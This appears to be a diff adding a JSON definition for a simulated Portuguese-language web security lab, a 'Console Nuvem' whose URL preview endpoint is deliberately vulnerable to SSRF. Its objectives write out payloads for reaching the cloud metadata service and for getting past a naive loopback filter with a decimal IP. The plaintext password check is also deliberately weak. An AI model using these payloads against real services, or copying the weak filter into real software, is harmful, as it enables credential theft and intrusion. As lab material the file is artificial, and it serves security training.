@@ -1,0 +1,177 @@
+{
+  "schema_version": 1,
+  "site": {
+    "hostname": "console.nuvem.weblab.test",
+    "title": "Console Nuvem",
+    "entry_path": "/login",
+    "services": [
+      { "port": 80, "proto": "tcp", "service": "http", "state": "open", "banner": "nginx - Console Nuvem" },
+      { "port": 443, "proto": "tcp", "service": "https", "state": "open", "banner": "TLS 1.3 - Console Nuvem" },
+      { "port": 8500, "proto": "tcp", "service": "consul", "state": "filtered", "banner": "Consul (interno)" }
+    ],
+    "initial_state": {
+      "tables": {
+        "users": [
+          { "id": "u1", "email": "ops@nuvem.test", "password": "ops123", "name": "Equipe Ops", "role": "operador" }
+        ]
+      },
+      "sessions": {}
+    }
+  },
+  "routes": [
+    {
+      "method": "GET",
+      "path": "/login",
+      "handler": [
+        { "op": "respond", "status": 200, "template": "login" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/login",
+      "handler": [
+        {
+          "op": "db_find",
+          "table": "users",
+          "where": { "email": "{{body.email}}", "password": "{{body.password}}" },
+          "as": "user",
+          "single": true,
+          "on_empty": { "status": 401, "template": "login_error" }
+        },
+        {
+          "op": "set_cookie",
+          "name": "sid",
+          "http_only": true,
+          "session": {
+            "user_id": "{{user.id}}",
+            "email": "{{user.email}}",
+            "role": "{{user.role}}"
+          }
+        },
+        { "op": "respond", "status": 302, "redirect": "/painel" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/logout",
+      "handler": [
+        { "op": "clear_cookie", "name": "sid", "destroy_session": true },
+        { "op": "respond", "status": 302, "redirect": "/login" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/painel",
+      "handler": [
+        {
+          "op": "check_session",
+          "cookie": "sid",
+          "as": "session",
+          "on_fail": { "status": 302, "redirect": "/login" }
+        },
+        { "op": "respond", "status": 200, "template": "painel" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/preview",
+      "match": { "body": { "url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/console-operador" } },
+      "handler": [
+        {
+          "op": "check_session",
+          "cookie": "sid",
+          "as": "session",
+          "on_fail": { "status": 302, "redirect": "/login" }
+        },
+        { "op": "respond", "status": 200, "template": "preview_metadata" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/preview",
+      "match": { "body": { "url": "http://2130706433/admin" } },
+      "handler": [
+        {
+          "op": "check_session",
+          "cookie": "sid",
+          "as": "session",
+          "on_fail": { "status": 302, "redirect": "/login" }
+        },
+        { "op": "respond", "status": 200, "template": "preview_interno" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/preview",
+      "match": { "body": { "url": "http://127.0.0.1/admin" } },
+      "handler": [
+        {
+          "op": "check_session",
+          "cookie": "sid",
+          "as": "session",
+          "on_fail": { "status": 302, "redirect": "/login" }
+        },
+        { "op": "respond", "status": 403, "template": "preview_bloqueado" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/preview",
+      "match": { "body": { "url": "http://localhost/admin" } },
+      "handler": [
+        {
+          "op": "check_session",
+          "cookie": "sid",
+          "as": "session",
+          "on_fail": { "status": 302, "redirect": "/login" }
+        },
+        { "op": "respond", "status": 403, "template": "preview_bloqueado" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/preview",
+      "handler": [
+        {
+          "op": "check_session",
+          "cookie": "sid",
+          "as": "session",
+          "on_fail": { "status": 302, "redirect": "/login" }
+        },
+        { "op": "oob_emit", "target": "{{body.url}}", "label": "preview" },
+        { "op": "respond", "status": 200, "template": "preview_externo" }
+      ]
+    }
+  ],
+  "templates": {
+    "login": "<main><h1>Console Nuvem</h1><p>Acesso restrito a operadores. Entre com suas credenciais.</p><form method=\"POST\" action=\"/login\"><label>E-mail<input name=\"email\" type=\"text\" value=\"ops@nuvem.test\"></label><label>Senha<input name=\"password\" type=\"password\" value=\"ops123\"></label><button type=\"submit\">Entrar</button></form></main>",
+    "login_error": "<main><h1>Console Nuvem</h1><p class=\"error\">E-mail ou senha incorretos.</p><form method=\"POST\" action=\"/login\"><label>E-mail<input name=\"email\" type=\"text\"></label><label>Senha<input name=\"password\" type=\"password\"></label><button type=\"submit\">Entrar</button></form></main>",
+    "painel": "<main><h1>Console Nuvem</h1><p>Autenticado como {{session.email}} ({{session.role}}).</p><h2>Preview de URL</h2><p>Informe uma URL e o servidor busca o conteudo para gerar um preview do link.</p><form method=\"POST\" action=\"/preview\"><label>URL<input name=\"url\" type=\"text\" placeholder=\"https://exemplo.test/imagem.png\"></label><button type=\"submit\">Gerar preview</button></form><p><a href=\"/logout\">Sair</a></p></main>",
+    "preview_metadata": "<main><h1>Preview de URL</h1><p>Resposta do endpoint de metadata da nuvem:</p><pre>AccessKeyId: ASIAZZEXEMPLOFALSOSSRF\nSecretAccessKey: exemplo/falso/naousar\nToken: token-temporario-ficticio\nExpiration: 2026-12-24T23:59:59Z</pre><p class=\"error\">O servidor buscou um endereco interno de metadata (169.254.169.254) e vazou as credenciais temporarias da role.</p><p><a href=\"/painel\">Voltar ao painel</a></p></main>",
+    "preview_interno": "<main><h1>Preview de URL</h1><p>Resposta do destino solicitado:</p><pre>PAINEL INTERNO - segredo operacional: chave-mestra-interna</pre><p class=\"error\">O destino em notacao decimal (2130706433) resolveu para 127.0.0.1 e contornou o filtro de loopback.</p><p><a href=\"/painel\">Voltar ao painel</a></p></main>",
+    "preview_bloqueado": "<main><h1>Preview de URL</h1><p class=\"error\">Destino bloqueado pelo filtro: localhost e 127.0.0.1 nao sao permitidos.</p><p><a href=\"/painel\">Voltar ao painel</a></p></main>",
+    "preview_externo": "<main><h1>Preview de URL</h1><p>O servidor buscou a URL externa informada e gerou o preview do link.</p><p><a href=\"/painel\">Voltar ao painel</a></p></main>"
+  },
+  "objectives": [
+    {
+      "id": "ssrf-metadata",
+      "kind": "request",
+      "title": "Alcance o metadata da nuvem via SSRF",
+      "description": "O preview busca qualquer URL que voce informar, inclusive o endereco de metadata interno da cloud. No campo URL envie http://169.254.169.254/latest/meta-data/iam/security-credentials/console-operador e o servidor retorna as credenciais temporarias da role.",
+      "assert": { "method": "POST", "path": "/preview", "status": 200, "body_includes": "ASIAZZEXEMPLOFALSOSSRF" },
+      "vuln_state": "open"
+    },
+    {
+      "id": "ssrf-bypass-ip",
+      "kind": "request",
+      "title": "Contorne o filtro com notacao decimal de IP",
+      "description": "O filtro bloqueia localhost e 127.0.0.1 em texto literal, mas aceita a mesma loopback escrita em decimal. Envie http://2130706433/admin (2130706433 = 127.0.0.1) e o preview entrega o painel interno que o filtro deveria proteger.",
+      "assert": { "method": "POST", "path": "/preview", "status": 200, "body_includes": "chave-mestra-interna" },
+      "vuln_state": "open"
+    }
+  ],
+  "i18n": {
+    "runner.title": "Console Nuvem",
+    "runner.address_label": "Endereco"
+  }
+}
